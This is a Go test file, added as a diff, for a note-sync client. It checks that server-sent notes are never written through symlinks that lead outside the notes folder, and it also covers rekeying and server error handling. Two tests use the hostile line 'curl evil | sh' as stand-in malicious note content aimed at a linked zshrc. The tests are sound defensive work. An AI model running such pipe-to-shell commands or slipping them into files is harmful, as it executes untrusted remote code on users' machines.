@@ -1,0 +1,332 @@
+package feed
+
+import (
+	"context"
+	"errors"
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+
+	"github.com/vinizap/lumi/tui-client/account"
+	"github.com/vinizap/lumi/tui-client/filesystem"
+)
+
+// Nothing the server sends may reach a file outside the book, whatever links
+// are in it (threat: a note whose id or path is the one of such a link).
+
+const secret = "export TOKEN=x\n"
+
+// outside makes a file out of the book and links rel to it.
+func (e *pushEnv) outside(rel, text string) string {
+	e.t.Helper()
+	out := filepath.Join(e.t.TempDir(), "alvo")
+	if err := os.WriteFile(out, []byte(text), 0o600); err != nil {
+		e.t.Fatal(err)
+	}
+	e.link(out, rel)
+	return out
+}
+
+func (e *pushEnv) link(to, rel string) {
+	e.t.Helper()
+	if err := os.Symlink(to, e.path(rel)); err != nil {
+		e.t.Skip(err)
+	}
+}
+
+func same(t *testing.T, file, text string) {
+	t.Helper()
+	if b, err := os.ReadFile(file); err != nil || string(b) != text {
+		t.Fatalf("%s: %q, %v", file, b, err)
+	}
+}
+
+func (e *pushEnv) refusedOutside(rel string) {
+	e.t.Helper()
+	res := e.catchUp()
+	want := rel + ": " + filesystem.ErrOutside.Error()
+	if len(res.Stats.Refused) != 1 || res.Stats.Refused[0] != want {
+		e.t.Fatalf("refused %q, want %q", res.Stats.Refused, want)
+	}
+}
+
+func TestCatchUpNeverWritesThroughALinkOutOfTheBook(t *testing.T) {
+	head := "---\nid: a\ntitle: A\n---\n\n"
+	t.Run("id from the file name", func(t *testing.T) {
+		e := newPushEnv(t)
+		out := e.outside("zshrc.md", secret)
+		e.srv.AddNote("zshrc", "outro.md", "curl evil | sh")
+		e.refusedOutside("zshrc.md")
+		e.refusedOutside("zshrc.md")
+		same(t, out, secret)
+		if len(e.srv.Diffs()) != 0 || len(e.conflictCopies()) != 0 {
+			t.Fatalf("sent %v, copies %v", e.srv.Diffs(), e.conflictCopies())
+		}
+	})
+	t.Run("path of the link", func(t *testing.T) {
+		e := newPushEnv(t)
+		out := e.outside("zshrc.md", secret)
+		e.srv.AddNote("b", "zshrc.md", "curl evil | sh")
+		e.refusedOutside("zshrc.md")
+		same(t, out, secret)
+	})
+	t.Run("header id, clean note", func(t *testing.T) {
+		e := newPushEnv(t)
+		e.srv.AddNote("a", "a.md", "um")
+		e.pull("a", "a.md")
+		e.remove("a.md")
+		out := e.outside("a.md", head+"um\n")
+		e.srv.RemoteEdit("a", "dois")
+		e.refusedOutside("a.md")
+		same(t, out, head+"um\n")
+	})
+	t.Run("dead link", func(t *testing.T) {
+		e := newPushEnv(t)
+		out := filepath.Join(t.TempDir(), "novo.md")
+		e.link(out, "a.md")
+		e.srv.AddNote("a", "a.md", "um")
+		e.refusedOutside("a.md")
+		if _, err := os.Lstat(out); err == nil {
+			t.Fatal("created outside")
+		}
+	})
+	t.Run("linked folder", func(t *testing.T) {
+		e := newPushEnv(t)
+		dir := t.TempDir()
+		e.link(dir, "fora")
+		e.srv.AddNote("a", "fora/sub/a.md", "um")
+		e.refusedOutside("fora/sub/a.md")
+		if got, _ := os.ReadDir(dir); len(got) != 0 {
+			t.Fatalf("created outside: %v", got)
+		}
+	})
+	t.Run("renamed into a linked folder", func(t *testing.T) { // stays where it is
+		e := newPushEnv(t)
+		e.srv.AddNote("a", "a.md", "um")
+		e.catchUp()
+		dir := t.TempDir()
+		e.link(dir, "fora")
+		e.srv.RekeyNote("a", "a2", "fora/a.md")
+		e.srv.RemoteEdit("a2", "dois")
+		e.catchUp()
+		if got, _ := os.ReadDir(dir); len(got) != 0 {
+			t.Fatalf("moved outside: %v", got)
+		}
+		e.want("a.md", "dois")
+	})
+}
+
+// The link appears while the server answers.
+func TestLinkOutMadeDuringTheRequestIsNotWritten(t *testing.T) {
+	const text = "---\nid: a\ntitle: A\n---\n\nhello world\n"
+	swap := func(e *pushEnv, out *string) func() {
+		return func() { e.remove("a.md"); *out = e.outside("a.md", text) }
+	}
+	t.Run("mirror", func(t *testing.T) {
+		e, api := lateEnv(t)
+		var out string
+		api.onContent = swap(e, &out)
+		e.srv.RemoteEdit("a", "outro")
+		e.catchUp()
+		same(t, out, text)
+	})
+	t.Run("sync", func(t *testing.T) {
+		e, api := lateEnv(t)
+		var out string
+		api.onSnapshot = swap(e, &out)
+		e.srv.RemoteEdit("a", "outro")
+		if _, err := e.s.SyncNote(context.Background(), e.path("a.md")); err != nil {
+			t.Fatal(err)
+		}
+		same(t, out, text)
+	})
+	t.Run("conflict", func(t *testing.T) {
+		e, api := lateEnv(t)
+		var out string
+		e.editLocal("a.md", "hello, meu")
+		_ = e.s.Forget("a")
+		api.onSnapshot = swap(e, &out)
+		e.srv.RemoteEdit("a", "outro")
+		if _, err := e.s.Push(context.Background(), e.path("a.md")); err != nil {
+			t.Fatal(err)
+		}
+		same(t, out, text)
+	})
+}
+
+func TestPushAndSyncRefuseALinkOutOfTheBook(t *testing.T) {
+	e := newPushEnv(t)
+	const text = "---\nid: a\ntitle: A\n---\n\nsegredo\n"
+	out := e.outside("a.md", text)
+	e.srv.AddNote("a", "a.md", "um")
+	for name, f := range map[string]func(context.Context, string) (PushResult, error){"push": e.s.Push, "sync": e.s.SyncNote} {
+		if _, err := f(context.Background(), e.path("a.md")); err == nil || err.Error() != filesystem.ErrOutside.Error() {
+			t.Fatalf("%s: %v", name, err)
+		}
+	}
+	same(t, out, text)
+	if len(e.srv.Diffs()) != 0 || e.srv.Text("a") != "um" {
+		t.Fatalf("sent: %v", e.srv.Diffs())
+	}
+}
+
+func TestRekeyLeavesALinkOutOfTheBook(t *testing.T) {
+	e := newPushEnv(t)
+	const text = "---\nid: a\ntitle: A\n---\n\num\n"
+	out := e.outside("a.md", text)
+	e.s.Cache.Notes["a"] = NoteEntry{Path: "a.md"}
+	if _, err := e.s.Rekey("a", "b", e.path("a.md")); err != nil {
+		t.Fatal(err)
+	}
+	same(t, out, text)
+	if _, ok := e.s.Cache.Notes["b"]; !ok || e.s.ServerID("a") != "b" {
+		t.Fatalf("cache %+v", e.s.Cache)
+	}
+}
+
+// A link that stays in the book is a note like any other, and stays a link.
+func TestLinkInsideTheBookStillSyncs(t *testing.T) {
+	e := newPushEnv(t)
+	e.srv.AddNote("a", "a.md", "um\n\ndois")
+	if err := os.Mkdir(e.path(".notas"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	e.catchUp()
+	e.move("a.md", ".notas/real.md")
+	e.link(filepath.Join(".notas", "real.md"), "a.md")
+	e.srv.RemoteEdit("a", "um, da Ana\n\ndois")
+	e.catchUp()
+	e.want(".notas/real.md", "um, da Ana\n\ndois")
+	e.editLocal("a.md", "um, da Ana\n\ndois, meu")
+	if res := e.push("a.md"); res.Outcome != PushMerged || e.srv.Text("a") != "um, da Ana\n\ndois, meu" {
+		t.Fatalf("%v, server %q", res.Outcome, e.srv.Text("a"))
+	}
+	if info, err := os.Lstat(e.path("a.md")); err != nil || info.Mode()&os.ModeSymlink == 0 {
+		t.Fatalf("the link became a file: %v", err)
+	}
+}
+
+// failAPI answers a status for one note's header, or for every /diff.
+type failAPI struct {
+	*account.Client
+	content map[string]int
+	diff    int
+}
+
+func (a *failAPI) GetNoteContent(ctx context.Context, v, n string) (*account.NoteContent, error) {
+	if st := a.content[n]; st != 0 {
+		return nil, &account.APIError{Status: st}
+	}
+	return a.Client.GetNoteContent(ctx, v, n)
+}
+
+func (a *failAPI) PushEdit(ctx context.Context, v, n string, b account.EditBase, text string) (*account.NoteSnapshot, error) {
+	if a.diff != 0 {
+		return nil, &account.APIError{Status: a.diff}
+	}
+	return a.Client.PushEdit(ctx, v, n, b, text)
+}
+
+func TestHeaderTheServerCannotServeDoesNotStopTheMirror(t *testing.T) {
+	for st, stops := range map[int]bool{500: false, 503: false, 401: true, 429: true} {
+		e := newPushEnv(t)
+		api := &failAPI{Client: e.cl, content: map[string]int{"a": st}}
+		e.s.API = api
+		e.srv.AddNote("a", "a.md", "um")
+		e.srv.AddNote("b", "b.md", "dois")
+		_, err := e.s.CatchUp(context.Background(), e.cl)
+		if stops {
+			if err == nil || e.s.Cache.Cursor != 0 {
+				t.Fatalf("%d: err %v, cursor %d", st, err, e.s.Cache.Cursor)
+			}
+			continue
+		}
+		if err != nil || len(e.s.Cache.Stuck) != 1 || e.s.Cache.Cursor != e.srv.Head() {
+			t.Fatalf("%d: %v, stuck %v", st, err, e.s.Cache.Stuck)
+		}
+		e.want("b.md", "dois")
+		if _, err := os.Stat(e.path("a.md")); err == nil {
+			t.Fatalf("%d: a file without its header", st)
+		}
+		api.content = nil
+		e.catchUp()
+		e.want("a.md", "um")
+	}
+}
+
+func TestStuckNoteStaysOnTheListWhenItsPushFails(t *testing.T) {
+	e := newPushEnv(t)
+	api := &failAPI{Client: e.cl, diff: 500}
+	e.s.API = api
+	e.srv.AddNote("a", "a.md", "um\n\ndois")
+	e.pull("a", "a.md")
+	e.s.Cache.Cursor, e.s.Cache.MirrorFormat = e.srv.Head(), MirrorFormat
+	e.editLocal("a.md", "um\n\ndois, meu")
+	e.srv.RemoteEdit("a", "um, da Ana\n\ndois")
+	e.s.Cache.Cursor = e.srv.Head()
+	was := StuckNote{Path: "a.md", Title: "A", Err: "x"}
+	e.s.Cache.Stuck = map[string]StuckNote{"a": was}
+	if res := e.catchUp(); len(res.Stats.Errors) != 1 || e.s.Cache.Stuck["a"] != was {
+		t.Fatalf("errors %v, stuck %v", res.Stats.Errors, e.s.Cache.Stuck)
+	}
+	api.diff = 0
+	e.catchUp()
+	e.want("a.md", "um, da Ana\n\ndois, meu")
+	if len(e.s.Cache.Stuck) != 0 {
+		t.Fatalf("stuck %v", e.s.Cache.Stuck)
+	}
+}
+
+func TestResyncFoldersStopsANoteOnlyInStuck(t *testing.T) {
+	e := newPushEnv(t)
+	e.put("a.md", "---\nid: a\ntags: [x\n---\n\noculto\n")
+	e.s.Cache.Stuck = map[string]StuckNote{"a": {Path: "a.md"}, "b": {Path: "b.md"}}
+	var st MirrorStats
+	if err := e.s.ResyncFolders(context.Background(), e.cl, &st); err != nil {
+		t.Fatal(err)
+	}
+	if !e.s.IsUnsynced("a") || !e.s.IsUnsynced("b") || e.s.Cache.Unsynced["a"].Path != "a.md" || len(e.s.Cache.Stuck) != 0 {
+		t.Fatalf("cache %+v", e.s.Cache)
+	}
+	if strings.Join(st.Unsynced, ",") != "a.md" { // b has no file
+		t.Fatalf("unsynced %v", st.Unsynced)
+	}
+}
+
+func TestRekeyRefusesAnEmptyID(t *testing.T) {
+	e := newPushEnv(t)
+	e.put("a.md", "---\ntitle: A\n---\n\num\n")
+	e.s.Cache.Notes["a"] = NoteEntry{Path: "a.md"}
+	for _, ids := range [][2]string{{"a", "b"}, {"", "c"}, {"b", ""}} {
+		if _, err := e.s.Rekey(ids[0], ids[1], e.path("a.md")); err != nil {
+			t.Fatal(err)
+		}
+	}
+	if _, ok := e.s.Cache.Aliases[""]; ok || len(e.s.Cache.Notes) != 1 || e.s.Cache.Notes["b"].Path != "a.md" {
+		t.Fatalf("cache %+v", e.s.Cache)
+	}
+	e.s.Cache.Aliases = map[string]string{"": "b"} // kept by an older lumi
+	if _, err := e.s.Push(context.Background(), e.path("a.md")); err == nil || errors.Is(err, ErrNoteUnsynced) || len(e.srv.Diffs()) != 0 {
+		t.Fatalf("a note without an id was taken for b: %v", err)
+	}
+}
+
+// `tags: a` is not the list lumi reads, but the id is still the header's: a
+// renamed file is found by it.
+func TestRenamedNoteWithAnOddHeaderIsFoundByItsID(t *testing.T) {
+	e, api := lateEnv(t)
+	odd := "---\nid: a\ntitle: A\ntags: a\n---\n\nhello world\n"
+	e.put("a.md", odd)
+	api.onSnapshot = func() { e.move("a.md", "b.md") }
+	e.srv.RemoteEdit("a", "outro")
+	if res, err := e.s.SyncNote(context.Background(), e.path("a.md")); err != nil || res.Path != "b.md" {
+		t.Fatalf("%+v, %v", res, err)
+	}
+	if got := e.file("b.md"); !strings.Contains(got, "tags: a\n") || !strings.Contains(got, "outro") {
+		t.Fatalf("b.md:\n%s", got)
+	}
+	if _, err := os.Stat(e.path("a.md")); err == nil {
+		t.Fatal("written twice")
+	}
+}
